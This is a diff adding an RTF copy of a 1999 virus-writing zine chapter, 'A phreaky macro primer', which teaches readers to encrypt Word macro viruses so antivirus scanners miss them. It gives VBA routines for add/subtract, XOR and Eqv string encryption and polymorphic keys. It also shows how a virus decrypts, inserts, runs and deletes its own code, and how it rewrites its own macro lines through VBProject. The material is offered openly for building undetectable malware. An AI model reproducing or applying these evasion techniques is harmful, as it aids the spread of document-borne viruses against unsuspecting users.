@@ -1,0 +1,294 @@
+{\rtf1\ansi\deff0{\fonttbl{\f0\fmodern\fprq1\fcharset0 Courier New;}}
+{\colortbl ;\red192\green192\blue192;}
+\viewkind4\uc1\pard\cf1\lang3079\f0\fs16 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[\b LineZer0 Network 99\b0 ]=-=\par
+                                                      ?    ?    ?        \par
+                                                        ?  ____  \par
+                                                          /    \\ ?\par
+      \b A phreaky macro primer v0.1                     \b0 ?  / \\ _  \\  ?\par
+      .by jackie / Metaphase                            ( .\b o o\b0 .  ) ___\par
+                                                      __/   ^    \\/   \\\par
+                                                     /  \\___o____      \\\par
+=-=[ \b Encryption\b0  ]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-\par
+\par
+     .Introduction to encryption\par
+     .Encryption technics\par
+     .Using Encryption\par
+                               \par
+   [ \b Music\b0  ]\par
+  \par
+     .Machine Head .The burning red\par
+     .Life of Agony .Ugly     \par
+     .Nirvana .Unplugged in New York\par
+\par
+\par
+\b .Introduction to Encryption\par
+\b0\par
+    Hi kids,  welcome to the  encryption part of my guide.  Well encryption\par
+for your macro is a nice way to protect your virus against detection.  It's\par
+my favourite one. ; ) So you may now think about how we can encrypt our bug\par
+to make it unscannable?  Well,  we do not encrypt our bits like in good asm\par
+viruses but  we can encrypt  our commands to hide it from AV scanners.  Ok,\par
+first a bit of theory in encryption, that you understand what I mean. If we\par
+take the string  'Hello'  and change it's characters to the next following,\par
+then our string would be 'Ifmmp'.  Well this is just a very very simple and\par
+very lame technic, but it does it's work. So just get in your mind that our\par
+encryption will  always be  based on character exchanging.  For this we can\par
+use different logical operator which I will explain later. I also found two\par
+nice technics  which do not use these operators  but encrypt the code fine.\par
+For the  encryption with the logical operators,  we always have to define a\par
+key. This key encrypt/decrypts our code. If this key remains the same every\par
+infection we can call it basic encryption but if the key changes every inf-\par
+ection, we call it polymorphic encryption.  ; )  As you now may  can think,\par
+the second one, encryption with different keys, is the better one.  Ok, now\par
+we gonna  take a look on some different  methods we can use to  encrypt our\par
+code.\par
+\par
+\par
+\b .Encryption technics\par
+\b0\par
+\i  .Add/Substract method\par
+\i0\par
+    Here I will explain you some encryption technics you can use to encrypt\par
+your macro bug. Ok, first I will start with the simple and easy ones, where\par
+we add/substract a number from ascii value of each sign. Similar to add/sub\par
+in asm! ; ). I will now give you an example of this and see the use in your\par
+macro at the next section.  For our example I take the string stored in the\par
+variable and add 23 to each ascii sign.\par
+\par
+ OldString = "This is a test!"\par
+\par
+ For i = 1 To Len(OldString)\par
+  NewString = NewString & Chr(Asc(Mid(OldString, i, 1)) + 23)\par
+ Next\par
+\par
+    After this the encrypted string 'NewString' would be 'k\'80\'8a7\'80\'8a7x7\'8b|\'8a\'8b8'.\par
+The problem with this is,  that we have to use a different encryption & de-\par
+cryption routine,  because to decrypt our string again we have to substract\par
+23 from the ascii signs. Well, no problem with the following routine.\par
+\par
+ OldString = "k\'80\'8a7\'80\'8a7x7\'8b|\'8a\'8b8"\par
+\par
+ For i = 1 To Len(OldString)\par
+  NewString = NewString & Chr(Asc(Mid(OldString, i, 1)) - 23)\par
+ Next\par
+\par
+    This routine would  decrypt our string again to  'This is a test!' . Of\par
+course  you can  use higher numbers to  add or substract,  but keep in mind\par
+that the  highest number of ascii signs is 255.  If you get higher than 255\par
+your code will crash.  You can also first substract  a number to encrypt it\par
+and the add a number to decrypt it again, well it is your decision.\par
+\par
+    This technics are asymmetric encryptions, because you can't use the en-\par
+cryption routine as a decryption routine.\par
+\par
+\par
+\i  .XOR method\par
+\i0\par
+    Well, why 'famous'? Hmm...it is the basic encryption a normal asm virus\par
+uses. A short example how XOR works. If we take two numbers, 5 and 3 and\par
+use both with XOR we get as result 6. A little graphic will explain.\par
+\par
+                  5  XOR  3             =             6\par
+           00000101  XOR  00000011      =      00000110\par
+\par
+    Ok, the XOR operator uses binary to compare the two operands, so I show\par
+it also with binary.  As you know or not in binary we only have 0 and 1. So\par
+XOR looks for  each bit of the two  operands and if it is equal it makes it\par
+different.  If you take our example,  the zero bit in both is 1 so the zero\par
+bit in the result will be 0. First bit is in both different so it takes the\par
+higher, 1.  The second bit is again different so it takes again the 1.  Our\par
+result is now 00000110 which is 6 in decimal. Well are you confused? Ok, if\par
+yes then  I will bring now more confusion  in your head.  So what if we use\par
+XOR  on result with one of  the two operands we used first ?  Do you have a\par
+clue?  Well here is the example\par
+\par
+                  6  XOR  3             =             5\par
+           00000110  XOR  00000011      =      00000101\par
+\par
+    As you see,  XOR takes again each bit of the  two operands and compares\par
+it. The zero bit is different so in our result byte the zero bit will be 1.\par
+First bit is equal so XOR makes it 0 and last second bit is different so it\par
+is 1. If we translate it back to decimal, our result is 5. If this confuses\par
+you too much,  hehehe,  don't care now,  you will need it when you start to\par
+code real viruses in ASM.  For now you can use this command without knowing\par
+what it really does ;P. So, now an example for VBA.\par
+\par
+ OurString = "This is a test!"\par
+\par
+ For i = 1 To Len(OurString)\par
+  NewAscii = NewAscii & Chr(Asc(Mid(OurString, i, 1)) Xor 23)\par
+ Next\par
+\par
+    The encrypted string in 'NewAscii' would now be 'C~d7~d7v7crdc6'.  The\par
+very good on XOR is that we can use this  routine to decrypt the string ag-\par
+ain. As you see, our key is again '23'.  Of course you can change this key,\par
+but remember that you have to decrypt  code you encrypted with the same key\par
+again. Otherwise your code will be destroyed. I have here a little table to\par
+get this XOR on you.\par
+\par
+       Bit in      Bit in\par
+      Operand1    Operand2    Result \par
+     .-------------------------------.\par
+     |    0     |    0     |    0    |\par
+     |    0     |    1     |    1    |\par
+     |    1     |    0     |    1    |\par
+     |    1     |    1     |    0    |\par
+     `-------------------------------\'b4\par
+\par
+\i  .Equivalent method\par
+\i0\par
+    You may wonder why use equivalent of something to encrypt, yah it works\par
+pretty fine.  Eqv does exact the difference to Xor, just take a look on the\par
+little cheesy graphic I did, to see what I mean. (You love my cheesy graph-\par
+ics,  don't you?)  And by the way, I was the first  who used this tech in a\par
+macro bug.  Eqv performs a logical equivalence on two expressions.  Same as\par
+our beloved Xor command, Eqv performs a bitwise comparison.\par
+\par
+        Bit in      Bit in  \par
+       Operand1    Operand2   Result\par
+     .-------------------------------.\par
+     |    0     |    0     |    1    |\par
+     |    0     |    1     |    0    |\par
+     |    1     |    0     |    0    |\par
+     |    1     |    1     |    1    |\par
+     `-------------------------------\'b4\par
+\par
+    Well, as you see it does the opposite to XOR and finds the equivalent\par
+of the bit we are comparing. So I am not gonna say more to this.\par
+\par
+ OurString = "This is a test!"\par
+\par
+ For i = 1 To Len(OurString)\par
+  temp1 = Asc(Mid(OurString, i))\par
+  temp2 = temp1 Eqv 153 * -1\par
+  NewAscii = NewAscii & Chr(temp2)\par
+ Next\par
+\par
+    As a result, we would get '\'cc\'f0\'f1\'eb\'b8\'f1\'eb\'b8\'f9\'b8\'ec\'fd\'eb\'ec\'b9' in our variable 'NewAscii'.\par
+Well, let me explain this routine a bit. First of all we need to get a sin-\par
+gle ascii value  into our variable temp1.  Then we use this value  with the\par
+logical operator 'Eqv'.  'Eqv' would return a negative value so we multiply\par
+it with -1, after that normal method to get a character back. Ok, this will\par
+work also backwards,  so if you replace the value of OurString with the one\par
+you got in NewAscii  you will see the original string again.  For a working\par
+example of this technic check Class.Equivalent, you can find it in the app-\par
+endix.\par
+\par
+    The Xor and the Eqv encryption technics use the same encryption and de-\par
+cryption routine. This is called symmetric encryption. Of course you can be\par
+so kind and use multiple layer encryption. I used it in one of my bugs, but\par
+I don't remember in what. X-D Ok, I am sure I already said too much, so for\par
+sure there are more logical operators you can use for encryption but I just\par
+give you here the basic ones. I hope you could understand what they do. Now\par
+we will take a look on the  basic use of these technics in your macro bugs.\par
+\par
+\par
+\b .Using Encryption\par
+\b0\par
+    Ok, basically we use two technics for encryption in your macro bug. The\par
+first one is to store all encrypted code in arrays, the first Word 97 macro\par
+which used encryption was W97M.Optiz written by me. The source was included\par
+in LineZer0 Network Zine #1.  It used arrays to store the code. Well, now a\par
+little sceme how it works.\par
+\par
+\par
+  .---------------------.  Well, may it sounds a bit confusing to you, but\par
+  | A sub that contains |  it isn't. Ok, a bit. If we take Optiz, it tries\par
+  | encrypted code in   |  to encrypt  the code stored in arrays,  inserts\par
+  | arrays and a call   |  it into an empty sub,  executes it and  deletes\par
+  | for crypt function  |  it afterwards.\par
+  .---------------------.\par
+  | An empty sub were   |  In this sub the code gets inserted.\par
+  | you can insert the  |\par
+  | decrypted code      |\par
+  .---------------------.\par
+  |   Crypt function    |  This function decrypts the encrypted code.\par
+  `---------------------\'b4\par
+\par
+    Let me show you  now some source code.  It is the just a  basic example\par
+how this could work in your macro virus.\par
+\par
+\par
+ OurCode(0) = "l\'8b=b\'8f\'8f\'8c\'8f=o\'82\'90\rquote\'8a\'82=k\'82\bullet\lquote "\par
+ OurCode(1) = "p\'82\lquote =^\'80\lquote\'86\ldblquote\'82|=Z=^\'80\lquote\'86\ldblquote\'82a\'8c\'80\rquote\'8a\'82\'8b\lquote Ks_m\'8f\'8c\'87\'82\'80\lquote Ks_`\'8c\'8a\'8d\'8c\'8b\'82\'8b\lquote\'90"\par
+ OurCode(2) = "p\'82\lquote =k\'8c\'8f\'8a~\'89|=Z=k\'8c\'8f\'8a~\'89q\'82\'8a\'8d\'89~\lquote\'82Ks_m\'8f\'8c\'87\'82\'80\lquote Ks_`\'8c\'8a\'8d\'8c\'8b\'82\'8b\lquote\'90"\par
+\par
+ For y = 0 To 2\par
+  VirusCode = VirusCode & Crypt(OurCode(y)) & VbCr\par
+ Next\par
+ \par
+ ...InsertLines 29, VirusCode\par
+\par
+ [Execute code]\par
+ \par
+ ...DeleteLines 29, 3\par
+\par
+ -\par
+\par
+ Private Function Crypt(OldString)\par
+  For i = 1 To Len(OldString)\par
+   Crypt = Crypt & Chr(Asc(Mid(OldString, i, 1)) + 29)\par
+  Next\par
+ End Function\par
+\par
+\par
+    What you see here is the technic which Optiz uses. This is just an exa-\par
+mple and you should use another one or not, whatever. So now to a more com-\par
+mon technic. Let me first explain a bit and then show some graphics. Ok, we\par
+gonna see here the common method. A sub, mainly a hook sub, contains a call\par
+for the crypt function that en/decrypts the code. After this call, it calls\par
+the sub that has the en/decrypted  code inside and executes the viral code.\par
+\par
+\par
+  .--------------------.   This sub, mostly a trigger sub, calls the de-\par
+  |  A sub that calls  |   cryption  function and after that a  call for \par
+  |  a crypt function  |   the sub that  contains the en/decrypted code.\par
+  .--------------------.\par
+  | A sub that has the |   This sub holds  the en/decrypted code inside.\par
+  | encrypted code in- |   The main virus code.\par
+  | side.              |\par
+  .--------------------.\par
+  |   Crypt function   |   This  function  decrypts the encrypted  code.\par
+  `--------------------\'b4\par
+\par
+\par
+  For y = 20 To 22\par
+   ThisDocument.VBProject.VBComponents(1).CodeModule.ReplaceLine _\par
+    y, Crypt(Mid(ThisDocument.VBProject.VBComponents(1).CodeModule _\par
+    .Lines(y, 1), 2), CryptKey)\par
+  Next\par
+\par
+  [Execute Code]\par
+\par
+  Private Function Crypt(What, CryptKey)\par
+   For x = 1 To Len(What)\par
+    Crypt = Crypt & Chr(Asc(Mid(What, x, 1)) Xor CryptKey)\par
+   Next\par
+  End Function\par
+  \par
+    The sub with the code we need to call, would look like that.\par
+\par
+ Private Sub VirusCode()\par
+ '\'c8\'e9\'a7\'c2\'f5\'f5\'e8\'f5\'a7\'d5\'e2\'f4\'f2\'ea\'e2\'a7\'c9\'e2\'ff\'f3\par
+ '\'c8\'f7\'f3\'ee\'e8\'e9\'f4\'a9\'d4\'e6\'f1\'e2\'c9\'e8\'f5\'ea\'e6\'eb\'d7\'f5\'e8\'ea\'f7\'f3\'a7\'ba\'a7\'af\'d5\'e9\'e3\'a7\-\'a7\'b7\'ae\par
+ '\'ce\'e1\'a7\'c6\'f7\'f7\'eb\'ee\'e4\'e6\'f3\'ee\'e8\'e9\'a9\'d1\'e2\'f5\'f4\'ee\'e8\'e9\'a7\'ba\'a7\'a5\'be\'a9\'b7\'a5\'a7\'d3\'ef\'e2\'e9\par
+ End Sub\par
+\par
+\par
+    This sub 'VirusCode' must contain a routine that encrypts the code just\par
+at the beginning of execution of the viral code, so that we can have to al-\par
+ready new encrypted code stored into a variable. Well, it sounds a bit con-\par
+fusing, but if you take a look at the source codes in the appendix, you may\par
+notice that it is damn easy, or not. ;)\par
+\par
+    Ok, that's for now all I have to say about encryption,  if you still do\par
+not understand something re read it again and again, once you have the clue\par
+you will see it's easy.  If you still have problems with this feel free and\par
+mail me. In that sence, happy encryption.\par
+\par
+\par
+                              -End Of Part#13-\par
+\par
+=-=[\b EOF\b0 ]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[\b LineZer0 Network 99\b0 ]=-=\par
+}
+ 
